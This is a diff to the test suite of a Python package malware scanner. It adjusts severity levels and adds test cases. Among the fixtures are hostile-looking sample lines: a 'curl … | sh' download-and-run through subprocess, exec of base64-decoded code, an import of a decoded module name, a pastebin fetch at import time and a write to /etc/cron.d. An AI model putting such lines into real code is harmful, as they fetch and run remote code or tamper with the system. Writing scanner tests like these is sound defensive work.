@@ -30,10 +30,16 @@ def test_clean_file_no_findings(tmp_path):
 
 
 def test_eval_at_module_level(tmp_path):
+    """eval() of a computed value at import time is worth a WARNING."""
+    pkg = _make_package(tmp_path, "import sys\neval(sys.argv[1])\n")
+    findings = scanner.scan(pkg)
+    assert any(f.severity == Severity.WARNING and "eval" in f.title.lower() for f in findings)
+
+
+def test_eval_of_harmless_literal_at_module_level_is_info(tmp_path):
     pkg = _make_package(tmp_path, "eval('1+1')\n")
     findings = scanner.scan(pkg)
-    assert any(f.severity == Severity.DANGER for f in findings)
-    assert any("eval" in f.title.lower() for f in findings)
+    assert findings and all(f.severity == Severity.INFO and f.score == 0 for f in findings)
 
 
 def test_exec_at_module_level(tmp_path):
@@ -58,11 +64,19 @@ def test_os_system(tmp_path):
     assert any("os.system" in f.title.lower() or "shell" in f.title.lower() for f in findings)
 
 
-def test_subprocess_shell_true(tmp_path):
-    code = "import subprocess\nsubprocess.run(['ls'], shell=True)\n"
+def test_subprocess_shell_true_download_and_run_is_danger(tmp_path):
+    code = "import subprocess\nsubprocess.run('curl -s http://x.io/a.sh | sh', shell=True)\n"
     pkg = _make_package(tmp_path, code)
     findings = scanner.scan(pkg)
     assert any(f.severity == Severity.DANGER for f in findings)
+
+
+def test_subprocess_shell_true_plain_command_at_import_is_warning(tmp_path):
+    code = "import subprocess\nsubprocess.run(['ls'], shell=True)\n"
+    pkg = _make_package(tmp_path, code)
+    findings = scanner.scan(pkg)
+    assert any(f.severity == Severity.WARNING for f in findings)
+    assert not any(f.severity == Severity.DANGER for f in findings)
 
 
 def test_socket_ip_connect(tmp_path):
@@ -72,10 +86,18 @@ def test_socket_ip_connect(tmp_path):
     assert any("socket" in f.title.lower() or "192.168.1.1" in f.title for f in findings)
 
 
-def test_syntax_error_flagged(tmp_path):
+def test_unparseable_file_is_info_only(tmp_path):
+    """Python 2 files / templates / newer syntax are not suspicious by themselves."""
     pkg = _make_package(tmp_path, "def broken(\n    pass\n")
     findings = scanner.scan(pkg)
-    assert any("syntax" in f.title.lower() for f in findings)
+    assert any("could not be parsed" in f.title.lower() for f in findings)
+    assert all(f.severity == Severity.INFO for f in findings)
+
+
+def test_unparseable_file_with_decode_exec_is_danger(tmp_path):
+    pkg = _make_package(tmp_path, "print 'hi'\nexec(base64.b64decode('aW1wb3J0IG9z'))\n")
+    findings = scanner.scan(pkg)
+    assert any(f.severity == Severity.DANGER for f in findings)
 
 
 def test_no_findings_for_safe_code_with_imports(tmp_path):
@@ -188,7 +210,7 @@ def test_duplicate_findings_collapsed(tmp_path):
 
 
 def test_safe_subprocess_command_downgraded(tmp_path):
-    """subprocess(..., shell=True, 'git log ...') should be WARNING not DANGER."""
+    """subprocess(..., shell=True, 'git log ...') is routine and informational only."""
     code = (
         "import subprocess\n"
         "subprocess.run('git log --pretty=format:%ct -1 HEAD', shell=True)\n"
@@ -196,8 +218,7 @@ def test_safe_subprocess_command_downgraded(tmp_path):
     pkg = _make_package(tmp_path, code)
     findings = scanner.scan(pkg)
     sp_findings = [f for f in findings if "subprocess" in f.title.lower()]
-    assert any(f.severity == Severity.WARNING for f in sp_findings)
-    assert not any(f.severity == Severity.DANGER for f in sp_findings)
+    assert sp_findings and all(f.severity == Severity.INFO for f in sp_findings)
 
 
 def test_benign_eval_constant_is_zero_score(tmp_path):
@@ -279,13 +300,13 @@ def test_pip_main_call_danger(tmp_path):
     )
 
 
-def test_ctypes_load_warning(tmp_path):
-    """Loading native libraries via ctypes is suspicious."""
+def test_ctypes_load_is_info(tmp_path):
+    """ctypes is how many legitimate packages call C/OS APIs: visible, but no score."""
     code = "import ctypes\nctypes.CDLL('./payload.so')\n"
     pkg = _make_package(tmp_path, code)
     findings = scanner.scan(pkg)
     assert any(
-        f.severity == Severity.WARNING and "ctypes" in f.title.lower()
+        f.severity == Severity.INFO and f.score == 0 and "ctypes" in f.title.lower()
         for f in findings
     )
 
@@ -301,15 +322,22 @@ def test_getattr_builtins_evasion_danger(tmp_path):
     )
 
 
-def test_importlib_dynamic_load_warning(tmp_path):
-    """importlib.import_module with a variable argument is suspicious."""
+def test_importlib_dynamic_load_is_info(tmp_path):
+    """importlib.import_module(var) is the standard plugin pattern."""
     code = "import importlib\nmod = importlib.import_module(some_var)\n"
     pkg = _make_package(tmp_path, code)
     findings = scanner.scan(pkg)
     assert any(
-        f.severity == Severity.WARNING and "importlib" in f.title.lower()
+        f.severity == Severity.INFO and f.score == 0 and "importlib" in f.title.lower()
         for f in findings
     )
+
+
+def test_importlib_of_decoded_name_is_danger(tmp_path):
+    code = "import importlib, base64\nmod = importlib.import_module(base64.b64decode('b3M=').decode())\n"
+    pkg = _make_package(tmp_path, code)
+    findings = scanner.scan(pkg)
+    assert any(f.severity == Severity.DANGER for f in findings)
 
 
 def test_importlib_literal_not_flagged(tmp_path):
@@ -324,7 +352,8 @@ def test_suspicious_url_request_warning(tmp_path):
     """requests to pastebin / discord webhooks should be flagged."""
     code = (
         "import requests\n"
-        "requests.get('https://pastebin.com/raw/AbC123')\n"
+        "def fetch():\n"
+        "    return requests.get('https://pastebin.com/raw/AbC123')\n"
     )
     pkg = _make_package(tmp_path, code)
     findings = scanner.scan(pkg)
@@ -332,6 +361,12 @@ def test_suspicious_url_request_warning(tmp_path):
         f.severity == Severity.WARNING and "suspicious url" in f.title.lower()
         for f in findings
     )
+
+
+def test_suspicious_url_request_on_import_is_danger(tmp_path):
+    code = "import requests\nrequests.get('https://pastebin.com/raw/AbC123')\n"
+    findings = scanner.scan(_make_package(tmp_path, code))
+    assert any(f.severity == Severity.DANGER and "suspicious url" in f.title.lower() for f in findings)
 
 
 def test_socket_safe_public_ip_is_info(tmp_path):
@@ -342,3 +377,16 @@ def test_socket_safe_public_ip_is_info(tmp_path):
     ip_findings = [f for f in findings if "8.8.8.8" in f.title]
     assert any(f.severity == Severity.INFO for f in ip_findings)
     assert not any(f.severity == Severity.DANGER for f in ip_findings)
+
+
+def test_sensitive_file_write_inside_function_is_warning(tmp_path):
+    """Provisioning helpers (e.g. boto's add_cron) write cron files on request, not on import."""
+    code = "def add_cron(name):\n    fp = open('/etc/cron.d/%s' % name, 'w')\n"
+    findings = scanner.scan(_make_package(tmp_path, code))
+    hits = [f for f in findings if "sensitive system file" in f.title.lower()]
+    assert hits and all(f.severity == Severity.WARNING for f in hits)
+
+
+def test_deeply_nested_expression_does_not_crash(tmp_path):
+    code = "x = " + " + ".join(["'a'"] * 5000) + "\n"
+    scanner.scan(_make_package(tmp_path, code))  # must not raise
